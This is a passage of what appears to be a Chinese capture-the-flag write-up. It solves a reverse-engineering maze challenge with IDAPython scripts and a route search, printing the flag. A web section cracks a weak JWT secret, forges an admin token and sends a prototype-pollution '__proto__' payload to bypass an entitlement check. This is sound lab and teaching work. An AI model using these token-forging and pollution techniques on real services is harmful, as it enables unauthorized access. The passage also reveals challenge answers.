+<p>int v12; &#x2F;&#x2F; eax</p>
+<p>int v13; &#x2F;&#x2F; edi</p>
+<p>int v14; &#x2F;&#x2F; ecx</p>
+<p>__int64 v15; &#x2F;&#x2F; rax</p>
+<p>__int64 v16; &#x2F;&#x2F; rcx</p>
+<p>__int64 v17; &#x2F;&#x2F; rdi</p>
+<p>__int64 v18; &#x2F;&#x2F; rsi</p>
+<p>__int64 i; &#x2F;&#x2F; rax</p>
+<p>__int64 v20; &#x2F;&#x2F; rax</p>
+<p>const unsigned __int16 *v22; &#x2F;&#x2F; rcx</p>
+<p>unsigned __int8 *v23; &#x2F;&#x2F; rax</p>
+<p>__int128 v24; &#x2F;&#x2F; [rsp+0h] [rbp-158h] BYREF</p>
+<p>__int128 v25; &#x2F;&#x2F; [rsp+10h] [rbp-148h]</p>
+<p>_DWORD v26[66]; &#x2F;&#x2F; [rsp+20h] [rbp-138h] BYREF</p>
+<p>char v27; &#x2F;&#x2F; [rsp+128h] [rbp-30h]</p>
+<p>unsigned __int64 v28; &#x2F;&#x2F; [rsp+138h] [rbp-20h]</p>
+<p>v28 &#x3D; __readfsqword(0x28u);</p>
+<p>v3 &#x3D; sub_15C0(a1, 25, a2);  &#x2F;*提交”进入25号房”这一步</p>
+<p>v4 &#x3D; 3;</p>
+<p>v5 &#x3D; v3;</p>
+<p>v6 &#x3D; “invalid final transition”;</p>
+<p>if ( !v5 )</p>
+<p>goto LABEL_15;</p>
+<p>v7 &#x3D; *(unsigned __int8 *)(a1 + 116); &#x2F;*提交后的步数*&#x2F;</p>
+<p>v8 &#x3D; *(_DWORD *)(a1 + 124); &#x2F;*总重*&#x2F;</p>
+<p>if ( (*(_BYTE *)(a1 + 116) &amp; 0x1F) !&#x3D; 0 )</p>
+<p>{</p>
+<p>v4 &#x3D; 2;</p>
+<p>v6 &#x3D; “The route is too heavy.”;</p>
+<p>if ( <strong>ROL4</strong>(v8 ^ 0x458F9A86, *(_BYTE *)(a1 + 116) &amp; 0x1F) !&#x3D; 523546763 )</p>
+<p>goto LABEL_15;</p>
+<p>v26[0] &#x3D; 843531334;</p>
+<p>LOBYTE(v26[1]) &#x3D; v7;</p>
+<p>}</p>
+<p>else</p>
+<p>{</p>
+<p>v4 &#x3D; 2;</p>
+<p>v6 &#x3D; “The route is too heavy.”;</p>
+<p>if ( v8 !&#x3D; 1522215437 )</p>
+<p>goto LABEL_15;</p>
+<p>v26[0] &#x3D; 843531334;</p>
+<p>LOBYTE(v26[1]) &#x3D; v7;</p>
+<p>if ( !(_BYTE)v7 )</p>
+<p>{</p>
+<p>v18 &#x3D; 9;</p>
+<p>v17 &#x3D; 8;</p>
+<p>v16 &#x3D; 7;</p>
+<p>v15 &#x3D; 6;</p>
+<p>v11 &#x3D; 5;</p>
+<p>goto LABEL_8;</p>
+<p>}</p>
+<p>}</p>
+<p>v9 &#x3D; 4 * v7;</p>
+<p>v10 &#x3D; 5;</p>
+<p>v11 &#x3D; v9 + 5;</p>
+<p>do</p>
+<p>{</p>
+<p>v12 &#x3D; *(unsigned __int16 *)(a1 + v10 + 125);</p>
+<p>v13 &#x3D; *(unsigned __int8 *)(a1 + v10 + 124);</p>
+<p>v14 &#x3D; *(unsigned __int8 *)(a1 + v10 + 123);</p>
+<p>v10 +&#x3D; 4;</p>
+<p>*(_DWORD *)((char *)&amp;v26[-1] + v10) &#x3D; v14 | ((v13 | (v12 &lt;&lt; 8)) &lt;&lt; 8);</p>
+<p>}</p>
+<p>while ( v10 !&#x3D; v11 );</p>
+<p>v15 &#x3D; v9 + 6;</p>
+<p>v16 &#x3D; v9 + 7;</p>
+<p>v17 &#x3D; v9 + 8;</p>
+<p>v18 &#x3D; v9 + 9;</p>
+<p>LABEL_8:</p>
+<p>*((_BYTE *)v26 + v11) &#x3D; v8;</p>
+<p>*((_BYTE *)v26 + v15) &#x3D; BYTE1(v8);</p>
+<p>*((_BYTE *)v26 + v16) &#x3D; BYTE2(v8);</p>
+<p>*((_BYTE *)v26 + v17) &#x3D; HIBYTE(v8);</p>
+<p>sub_3E70(v26, v18, &amp;v24);</p>
+<p>for ( i &#x3D; 0; i !&#x3D; 26; ++i )</p>
+<p>*(_BYTE *)(a1 + i + 406) &#x3D; *((_BYTE *)&amp;v24 + i) ^ byte_4430[i];</p>
+<p>v20 &#x3D; 0;</p>
+<p>memset(v26, 0, sizeof(v26));</p>
+<p>v24 &#x3D; 0;</p>
+<p>*(_BYTE *)(a1 + 432) &#x3D; 0;</p>
+<p>*(_QWORD *)(a1 + 440) &#x3D; 26;</p>
+<p>v25 &#x3D; 0;</p>
+<p>v27 &#x3D; 0;</p>
+<p>while ( (byte_41E4[v20] ^ *(_BYTE *)(a1 + v20 + 406)) &#x3D;&#x3D; byte_41E0[v20] )</p>
+<p>{</p>
+<p>if ( ++v20 &#x3D;&#x3D; 4 )</p>
+<p>{</p>
+<p>if ( *(_BYTE *)(a1 + 431) &#x3D;&#x3D; 125 )</p>
+<p>{</p>
+<p>v22 &#x3D; *__ctype_b_loc();</p>
+<p>v23 &#x3D; (unsigned __int8 *)(a1 + 406);</p>
+<p>while ( (v22[*v23] &amp; 0x4000) !&#x3D; 0 )</p>
+<p>{</p>
+<p>if ( ++v23 &#x3D;&#x3D; (unsigned __int8 *)(a1 + 432) )</p>
+<p>{</p>
+<p>v4 &#x3D; 1;</p>
+<p>v6 &#x3D; “The lightest route opens the exit.”;</p>
+<p>goto LABEL_15;</p>
+<p>}</p>
+<p>}</p>
+<p>}</p>
+<p>break;</p>
+<p>}</p>
+<p>}</p>
+<p>v4 &#x3D; 2;</p>
+<p>v6 &#x3D; “The exit rejects your route.”;</p>
+<p>*(_OWORD *)(a1 + 406) &#x3D; 0;</p>
+<p>*(_BYTE *)(a1 + 438) &#x3D; 0;</p>
+<p>*(_OWORD *)(a1 + 422) &#x3D; 0;</p>
+<p>*(_QWORD *)(a1 + 440) &#x3D; 0;</p>
+<p>LABEL_15:</p>
+<p>*(_DWORD *)(a1 + 108) &#x3D; v4;</p>
+<p>*(_QWORD *)(a1 + 448) &#x3D; v6;</p>
+<p>*(_QWORD *)(a1 + 384) &#x3D; 0;</p>
+<p>*(_QWORD *)(a1 + 392) &#x3D; 0;</p>
+<p>return v28 - __readfsqword(0x28u);</p>
+<p>}</p>
+<p>这段代码就是本题通关条件，称重等信息的全部内容。代码中两处”too heavy” 是同一个方程。所以通关重量要求只有：总重必须等于 ROR32(0x1F34B08B, c) ^ 0x458F9A86，其中 c &#x3D; (步数 &amp; 31)。</p>
+<p>称重过了以后，程序把你的整条路线装进缓冲区 v26：</p>
+<p>“FDG2”(4字节 magic, 0x32474446) + 步数(1字节) + 路线日志 n×{from,to,w16} + 总重(4字节小端)</p>
+<p>└──────────────── sub_3E70(这个缓冲, 长度 9+4n, 输出32字节) ─────────────┘</p>
+<p>复制</p>
+<p>sub_3E70 &#x3D; SHA-256（.rodata 的 0x4630 正是 SHA-256 初始向量；F5 sub_3E70 找 0x428A2F98 可 30 秒确认——可选项）</p>
+<p>取前 26 字节，逐字节 XOR byte_4430（0x4430 起 26 字节的 pad）→ 写进 note[26]（+406..431，+432 补 0，+440 存长度 26）</p>
+<p>这就是“runtime 现做文字”的答案：note 的内容 &#x3D; 哈希(你的路线) 异或 固定 pad。你的路线数据（每步 from、to、重量）参与哈希——只有精确那条路线，哈希结果才会“恰好是 flag”。</p>
+<ul>
+<li><p>那本题逻辑就如下：</p>
+</li>
+<li><p>程序只认一条精确路线（步数、每步 from&#x2F;to&#x2F;weight 全部进哈希，哈希结果即 flag）→ 你要找的就是那一串。离线找到后回放，二进制自己解密自己打印</p>
+</li>
+<li><p>2.总重目标是硬约束：sum &#x3D; ROR(0x1F34B08B, len&amp;31) ^ 0x458F9A86，而 sum ≤ 4480 → 目标 (len&amp;31, sum) 几乎唯一。</p>
+</li>
+<li><p>3.还缺的唯一数据 &#x3D; 全图边集（每条边的 from,to,val + 谁→哪张数组）。</p>
+</li>
+<li><p>我们在ida里面用python脚本获得数据shift+f2</p>
+</li>
+<li><p>import idc</p>
+</li>
+<li><p>def ror32(x, n):</p>
+</li>
+<li><p>n &amp;&#x3D; 31</p>
+</li>
+<li><p>return ((x &gt;&gt; n) | (x &lt;&lt; (32 - n))) &amp; 0xFFFFFFFF</p>
+</li>
+<li><p>print(“PAD26 &#x3D;”, [idc.get_wide_byte(0x4430 + i) for i in range(26)])</p>
+</li>
+<li><p>print(“KEY8  &#x3D;”, [idc.get_wide_byte(0x41E0 + i) for i in range(8)])</p>
+</li>
+<li><p>print(“T16 &#x3D;”, [idc.get_wide_dword(0x4460 + 4*i) for i in range(16)])</p>
+</li>
+<li><p>print(“T26 &#x3D;”, [idc.get_wide_dword(0x44A0 + 4*i) for i in range(26)])</p>
+</li>
+<li><p>T, K &#x3D; 0x1F34B08B, 0x458F9A86</p>
+</li>
+<li><p>for c in range(32):</p>
+</li>
+<li><p>t &#x3D; ror32(T, c) ^ K</p>
+</li>
+<li><p>if 1 &lt;&#x3D; t &lt;&#x3D; 70*64:</p>
+</li>
+<li><p>print(“TARGET c&#x3D;%d total&#x3D;%d” % (c, t))</p>
+</li>
+</ul>
+<p><img src="/images/jike-wp-65.png"></p>
+<ul>
+<li><p>PAD26 &#x3D; [24, 120, 212, 170, 244, 67, 126, 233, 230, 118, 147, 116, 77, 31, 194, 238, 217, 142, 133, 56, 160, 241, 171, 87, 33, 251]</p>
+</li>
+<li><p>KEY8  &#x3D; [244, 104, 145, 55, 167, 49, 210, 76]</p>
+</li>
+<li><p>T16 &#x3D; [3944143930, 1877529918, 3659147084, 3331042799, 2544278983, 2471018804, 3936381921, 1106929621, 1145562052, 2765024792, 2911414720, 2707480067, 2051201024, 2426685491, 3739542914, 1694982205]</p>
+</li>
+<li><p>T26 &#x3D; [3592904107, 3782857273, 444072917, 3037680137, 916210617, 3822783301, 21572904, 255399768, 2573712793, 4170930985, 353279379, 304195979, 2602426445, 3314644676, 610661392, 1592455699, 589520134, 4109140508, 714199645, 2550252291, 1766861267, 1422250024, 658611911, 984644113, 1504550383, 3142912251]</p>
+</li>
+<li><p>TARGET c&#x3D;9 total&#x3D;222</p>
+</li>
+<li><p>由数据我们可以得到：</p>
+</li>
+<li><p>T26（26 个 DWORD             重量公式的“出发房表”</p>
+</li>
+<li><p>T16（16 个 DWORD             重量公式的“两端和表”</p>
+</li>
+<li><p>PAD26（0x4430 的 26 字节）     flag 解密用 pad</p>
+</li>
+<li><p>KEY8（0x41E0 的 8 字节）       flag 校验字节</p>
+</li>
+<li><p>TARGET c&#x3D;9 total&#x3D;222             通关硬指标：总重 222、步数 9 或 41</p>
+</li>
+<li><p>我们现在还缺少边清单:重量公式是 w(from, to, val)——from、To、val 三个输入。其中 val 存在边记录里，每条边一条记录。这个清单有多少条、每条的三个数字是多少、分别挂在哪个出发点名下.这些我们要做的就是找他们。</p>
+</li>
+<li><p>我们找边表地址得到</p>
+</li>
+</ul>
+<p><img src="/images/jike-wp-66.png"></p>
+<p>这里我们知道每个房间的处理器会把自己的边表地址写进 +384，我们找到一个房间的边表。在ida写脚本得到26个房间的值。</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br></pre></td><td class="code"><pre><span class="line">脚本;import idc, idautils, re</span><br><span class="line"></span><br><span class="line">def scan():</span><br><span class="line">    out = []</span><br><span class="line">    for f in idautils.Functions():</span><br><span class="line">        items = list(idautils.FuncItems(f))</span><br><span class="line">        for ea in items:</span><br><span class="line">            d = idc.generate_disasm_line(ea, 0)</span><br><span class="line">            if re.search(r&#x27;mov\s+.*\[r\w+\+180h\]\s*,\s*rax\s*$&#x27;, d):</span><br><span class="line">                room = None</span><br><span class="line">                for e2 in items:</span><br><span class="line">                    d2 = idc.generate_disasm_line(e2, 0)</span><br><span class="line">                    if re.match(r&#x27;cmp\s+byte\s+ptr\s+\[r\w+\+73h\]\s*,\s*(?:0x[0-9a-fA-F]+|\d+)\s*$&#x27;, d2):</span><br><span class="line">                        room = idc.get_operand_value(e2, 1); break</span><br><span class="line">                cnt = None</span><br><span class="line">                for e2 in items:</span><br><span class="line">                    d2 = idc.generate_disasm_line(e2, 0)</span><br><span class="line">                    if re.search(r&#x27;mov\s+.*\[r\w+\+188h\]\s*,\s*(?:0x[0-9a-fA-F]+|\d+)\s*$&#x27;, d2):</span><br><span class="line">                        v = idc.get_operand_value(e2, 1)</span><br><span class="line">                        if v: cnt = v</span><br><span class="line">                tbl = None; p = ea</span><br><span class="line">                for _ in range(40):</span><br><span class="line">                    p = idc.prev_head(p)</span><br><span class="line">                    if p &lt; f: break</span><br><span class="line">                    d3 = idc.generate_disasm_line(p, 0)</span><br><span class="line">                    if re.match(r&#x27;(?:lea|mov)\s+rax,\s*(?:offset\s+)?[A-Za-z_][A-Za-z0-9_]*\s*$&#x27;, d3):</span><br><span class="line">                        tbl = idc.get_operand_value(p, 1); break</span><br><span class="line">                recs = []</span><br><span class="line">                if tbl and cnt:</span><br><span class="line">                    for i in range(cnt):</span><br><span class="line">                        b = tbl + i*8</span><br><span class="line">                        recs.append((idc.get_wide_byte(b), idc.get_wide_dword(b+4)))</span><br><span class="line">                out.append((room, hex(tbl) if tbl else None, cnt, recs, idc.get_func_name(f)))</span><br><span class="line">    return out</span><br><span class="line"></span><br><span class="line">for o in scan():</span><br><span class="line">    print(&quot;room=%-3s table=%-10s cnt=%s edges=%s func=%s&quot; % (o[0], o[1], o[2], o[3], o[4]))</span><br><span class="line">print(&quot;KEY8_41E4 =&quot;, [idc.get_wide_byte(0x41E4+i) for i in range(8)])</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/jike-wp-67.png"></p>
+<p>就可以得到房间的边表地址。得到地址后就可以算出最后的flag。</p>
+<p>通关路线（9 步，总重 222）： 0 → 13 → 20 → 17 → 6 → 9 → 2 → 8 → 4 → 25</p>
+<p>补充：最后一步，怎么算出 flag</p>
+<ol>
+<li><p>先补一个黑盒里没讲清的坑：带 * 的边不是“重量非法”，而是目的地房间 5&#x2F;10&#x2F;22 本身不可进入——所有指向它们的边都会报 There is no way forward.，与重量无关。重量检查发生在目标房间的处理器里（例如进 9 号房时由 sub_23D0 校验上一跳重量），所以“走不走得通”和“重量合不合法”是两码事。</p>
+</li>
+<li><p>边表记录格式：每条 8 字节 &#x3D; {to(1字节), 填充3字节, val(4字节)}，条数写在 +392(0x188)。上面脚本里 i*8、b+4 就是按这个格式读的；val 不是重量，只是重量公式的原料。</p>
+</li>
+<li><p>求解：拿到全部边表后，逐条算 w &#x3D; T26[from] ^ (T16[(from+to)&amp;0xF] + ROR32(val, ((3*to)^(5*from)^7)&amp;31))，丢掉 w∉[1,70] 的边，再从 0 号房 DFS 找去 25 的路线，要求 (步数&amp;31)&#x3D;&#x3D;9 且总重&#x3D;&#x3D;222。结果唯一：0→13→20→17→6→9→2→8→4→25，每步 13+27+10+8+32+24+47+32+29&#x3D;222；41 步的情况无解。核心脚本（简版）：</p>
+</li>
+</ol>
+<ul>
+<li><h1 id="EDGES-T16-T26-PAD26-用上面-IDAPython-导出的数据填入"><a href="#EDGES-T16-T26-PAD26-用上面-IDAPython-导出的数据填入" class="headerlink" title="EDGES&#x2F;T16&#x2F;T26&#x2F;PAD26 用上面 IDAPython 导出的数据填入"></a>EDGES&#x2F;T16&#x2F;T26&#x2F;PAD26 用上面 IDAPython 导出的数据填入</h1></li>
+<li><p>def ror(x, n): n &amp;&#x3D; 31; return ((x &gt;&gt; n) | (x &lt;&lt; (32 - n))) &amp; 0xFFFFFFFF</p>
+</li>
+<li><p>def w(f, t, v): return T26[f] ^ ((T16[(f + t) &amp; 0xF] + ror(v, ((3*t) ^ (5*f) ^ 7) &amp; 31)) &amp; 0xFFFFFFFF)</p>
+</li>
+<li><p>good &#x3D; {}</p>
+</li>
+<li><p>for f, es in EDGES.items():</p>
+</li>
+<li><h1 id="排除指向不可进入房间-5-10-22-的边，再筛重量合法"><a href="#排除指向不可进入房间-5-10-22-的边，再筛重量合法" class="headerlink" title="排除指向不可进入房间 5&#x2F;10&#x2F;22 的边，再筛重量合法"></a>排除指向不可进入房间 5&#x2F;10&#x2F;22 的边，再筛重量合法</h1></li>
+<li><p>good[f] &#x3D; [(t, v) for t, v in es if t not in (5, 10, 22) and 1 &lt;&#x3D; w(f, t, v) &lt;&#x3D; 70]</p>
+</li>
+<li><p>def dfs(cur, path, tot):</p>
+</li>
+<li><p>if cur &#x3D;&#x3D; 25 and len(path) &#x3D;&#x3D; 10 and tot &#x3D;&#x3D; 222: print(“route:”, path)</p>
+</li>
+<li><p>if len(path) &gt; 10 or tot &gt; 222: return</p>
+</li>
+<li><p>for t, v in good.get(cur, []):</p>
+</li>
+<li><p>dfs(t, path + [t], tot + w(cur, t, v))</p>
+</li>
+<li><p>dfs(0, [0], 0)   # 输出 route: [0, 13, 20, 17, 6, 9, 2, 8, 4, 25]</p>
+</li>
+</ul>
+<ol start="4">
+<li><p>组包与 flag：把路线装成 “FDG2”(4字节) + 步数(1字节) + n×{from,to,w16} + 总重(4字节小端) → SHA-256 → 取前 26 字节 ⊕ PAD26 → flag &#x3D; <code>SYC&#123;3fd_5h0r7357_p47h_k3y&#125;</code>。校验三件套全过：前 4 字节满足 byte_41E4[i]^note[i]&#x3D;&#x3D;byte_41E0[i]（即以 “<code>SYC&#123;&quot; 开头）、第 26 字节 == 0x7D(&#39;&#125;</code>‘)、全部可打印——这也顺带确认了 sub_3E70 就是 SHA-256（离线用 hashlib 复算一致）。</p>
+</li>
+<li><p>回放验证：把 13, 20, 17, 6, 9, 2, 8, 4, 25 依次输入程序，程序会打印 The lightest route opens the exit. 并输出上面的 flag（见文末截图）。</p>
+</li>
+</ol>
+<p><img src="/images/jike-wp-68.png"></p>
+<h2 id="Web"><a href="#Web" class="headerlink" title="Web"></a>Web</h2><h3 id="大蒜哥"><a href="#大蒜哥" class="headerlink" title="大蒜哥"></a>大蒜哥</h3><p>先观察题目，我看到“让服务器相信你就是他”就觉得是身份伪造，大概率是 JWT 或者 Cookie。打开链接后先 F12 抓包。</p>
+<p><img src="/images/jike-wp-69.png"></p>
+<p>刷新页面，Network 里请求不多，动态请求主要是一个 vault。点开看请求头：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...</span><br></pre></td></tr></table></figure>
+
+<p>Cookie 里只有 _ga、_clck 这些统计用的，没有 session。所以这题的身份不在 Cookie，在 Authorization 的 JWT 里。</p>
+<p><img src="/images/jike-wp-70.png"></p>
+<p>把 JWT 解出来：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">Header:</span><br><span class="line">&#123;&quot;alg&quot;:&quot;HS256&quot;,&quot;typ&quot;:&quot;JWT&quot;&#125;</span><br><span class="line"></span><br><span class="line">Payload:</span><br><span class="line">&#123;</span><br><span class="line">  &quot;username&quot;: &quot;tingfeng&quot;,</span><br><span class="line">  &quot;uid&quot;: 2333,</span><br><span class="line">  &quot;iat&quot;: 1795328448,</span><br><span class="line">  &quot;exp&quot;: 1795335648,</span><br><span class="line">  &quot;iss&quot;: &quot;garlic-private-server&quot;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>我一开始抓到的 token 里是 “mode”: “visitor”，后来重新登录了一次，token 变成了 uid，没有 mode 了。所以后面测试都以最新的 token 为准。</p>
+<p>&#x2F;api&#x2F;vault 返回：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">&#123;&quot;mode&quot;:&quot;visitor&quot;,&quot;username&quot;:&quot;tingfeng&quot;&#125;</span><br></pre></td></tr></table></figure>
+
+<p>拿这个 token 直接请求 &#x2F;api&#x2F;admin&#x2F;games，返回 403：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">&#123;&quot;message&quot;:&quot;这里只对大蒜哥开放&quot;&#125;</span><br></pre></td></tr></table></figure>
+
+<p>说明服务端确实在验 JWT，而且权限不够。前端隐藏按钮没用，得从 token 下手。</p>
+<p>题面说“大蒜哥只记得自己随便设了个密钥”，这就是提示密钥很弱。HS256 是对称签名，签名和验签用同一个 secret，只要能猜出 secret，就能自己签 token。</p>
+<p>我写了个 Python 脚本，拿 token 的 header.payload 和签名，对字典里的每个候选算 HMAC-SHA256，再比对：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">mac = hmac.new(secret.encode(), signing_input, hashlib.sha256).digest()</span><br><span class="line">if hmac.compare_digest(mac, signature):</span><br><span class="line">    print(&quot;FOUND:&quot;, secret)</span><br></pre></td></tr></table></figure>
+
+<p>这个过程是离线的，不访问服务器，所以不用担心次数限制。字典跑到第 98 个的时候出了：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">[+] FOUND: 123123</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/jike-wp-71.png"></p>
+<p>拿到 123123 之后，把 payload 改成：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  &quot;username&quot;: &quot;garlic&quot;,</span><br><span class="line">  &quot;uid&quot;: 1,</span><br><span class="line">  &quot;mode&quot;: &quot;owner&quot;,</span><br><span class="line">  &quot;iat&quot;: 1795333162,</span><br><span class="line">  &quot;exp&quot;: 1795340362,</span><br><span class="line">  &quot;iss&quot;: &quot;garlic-private-server&quot;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>uid: 1 是照代码里 GARLIC #001 猜的。重新签名后请求 &#x2F;api&#x2F;vault：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  &quot;mode&quot;: &quot;owner&quot;,</span><br><span class="line">  &quot;username&quot;: &quot;大蒜哥&quot;,</span><br><span class="line">  &quot;consoleScript&quot;: &quot;/api/admin/console-script&quot;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>我伪造的 username 是 garlic，服务端返回的却是 大蒜哥。这说明它是按 uid: 1 去数据库查的真正 owner，然后把数据库里的用户名返回来了。</p>
+<p><img src="/images/jike-wp-72.png"></p>
+<p>一开始 iat 写的是 1700000000（2023 年），请求一直 401“登录状态无效”。后来把 iat 改成当前时间、exp 改成两小时后，才通过。说明服务端会校验 token 的时间。</p>
+<p>把新 token 写进 localStorage：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">localStorage.setItem(&quot;garlic_vault_token&quot;, forged);</span><br><span class="line">location.reload();</span><br></pre></td></tr></table></figure>
+
+<p>刷新后 Network 里多了 &#x2F;api&#x2F;vault、&#x2F;api&#x2F;admin&#x2F;games、&#x2F;api&#x2F;admin&#x2F;console-script 三个请求。</p>
+<p><img src="/images/jike-wp-73.png"></p>
+<p>&#x2F;api&#x2F;admin&#x2F;games 返回五个游戏：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  &quot;games&quot;: [</span><br><span class="line">    &#123;&quot;title&quot;:&quot;三男一狗&quot;,&quot;slug&quot;:&quot;three-men-one-dog&quot;,&quot;unlocked&quot;:true&#125;,</span><br><span class="line">    &#123;&quot;title&quot;:&quot;生还者的最后&quot;,&quot;slug&quot;:&quot;the-last-survivors&quot;,&quot;unlocked&quot;:true&#125;,</span><br><span class="line">    &#123;&quot;title&quot;:&quot;你的世界&quot;,&quot;slug&quot;:&quot;your-world&quot;,&quot;unlocked&quot;:true&#125;,</span><br><span class="line">    &#123;&quot;title&quot;:&quot;262K&quot;,&quot;slug&quot;:&quot;two-six-two-k&quot;,&quot;unlocked&quot;:true&#125;,</span><br><span class="line">    &#123;&quot;title&quot;:&quot;一男一女&quot;,&quot;slug&quot;:&quot;one-man-one-woman&quot;,&quot;unlocked&quot;:false&#125;</span><br><span class="line">  ]</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>只有 一男一女 是 unlocked: false，就是题面那张黑卡带。</p>
+<p><img src="/images/jike-wp-74.png"></p>
+<p>后台脚本里写死了：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">const gta6Endpoint = &quot;/api/admin/gta6/launch&quot;;</span><br><span class="line">const gta6Entitlement = &quot;gta6_play&quot;;</span><br></pre></td></tr></table></figure>
+
+<p>点 GTA6 会发：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">POST /api/admin/gta6/launch</span><br><span class="line">Content-Type: application/json</span><br><span class="line">Authorization: Bearer &lt;owner token&gt;</span><br><span class="line"></span><br><span class="line">&#123;&quot;game&quot;:&quot;gta6&quot;,&quot;settings&quot;:&#123;&quot;quality&quot;:&quot;ultra&quot;&#125;&#125;</span><br></pre></td></tr></table></figure>
+
+<p>返回 403：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">&#123;&quot;message&quot;:&quot;GTA6 仍处于锁定状态&quot;&#125;</span><br></pre></td></tr></table></figure>
+
+<p>后台脚本是动态加载的，前端拿到 consoleScript 后带 token 去请求，然后把返回的 JS 直接执行：</p>
+<p><img src="/images/jike-wp-75.png"></p>
+<p><img src="/images/jike-wp-76.png"></p>
+<p>接下来我试了很多：</p>
+<ul>
+<li><p>把 gta6_play 写进 JWT 的 entitlement、entitlements、permissions、gta6Entitlement；</p>
+</li>
+<li><p>放进 body、query、header、cookie；</p>
+</li>
+<li><p>猜 &#x2F;api&#x2F;admin&#x2F;gta6&#x2F;unlock、&#x2F;grant、&#x2F;purchase、&#x2F;api&#x2F;admin&#x2F;users&#x2F;1&#x2F;entitlements；</p>
+</li>
+<li><p>试 game 传其他游戏的 slug。</p>
+</li>
+</ul>
+<p>结果不是 403 就是 404。说明服务端不认这些位置，权限不是靠 JWT claim 或请求参数直接给的。</p>
+<p>后来我重新看 console-script，发现 launch 的 body 里有一个 settings 对象：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">&#123;&quot;game&quot;:&quot;gta6&quot;,&quot;settings&quot;:&#123;&quot;quality&quot;:&quot;ultra&quot;&#125;&#125;</span><br></pre></td></tr></table></figure>
+
+<p>这个 settings 是唯一可以控制的嵌套对象。服务端大概率会把它合并进用户对象，如果合并函数不安全，就可能原型链污染。</p>
+<p>JavaScript 里每个对象都有原型，属性找不到会沿着原型链往上找，最后到 Object.prototype。如果能把 Object.prototype.gta6_play 改成 true，那所有对象都会“看起来”有 gta6_play &#x3D; true。</p>
+<p>payload 不能写成 JS 对象字面量，因为 {<strong>proto</strong>: …} 会改掉对象自己的原型，JSON.stringify 不会把它当普通字段。要直接发原始 JSON 字符串：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">&#123;&quot;game&quot;:&quot;gta6&quot;,&quot;settings&quot;:&#123;&quot;quality&quot;:&quot;ultra&quot;,&quot;__proto__&quot;:&#123;&quot;gta6_play&quot;:true&#125;&#125;&#125;</span><br></pre></td></tr></table></figure>
+
+<p>发过去之后，服务端合并 settings，<strong>proto</strong> 被递归合并，污染了 Object.prototype。后面检查 user.gta6_play 时，user 自己没有这个属性，就沿原型链找到了 true，锁被绕过。</p>
+<p>返回：</p>
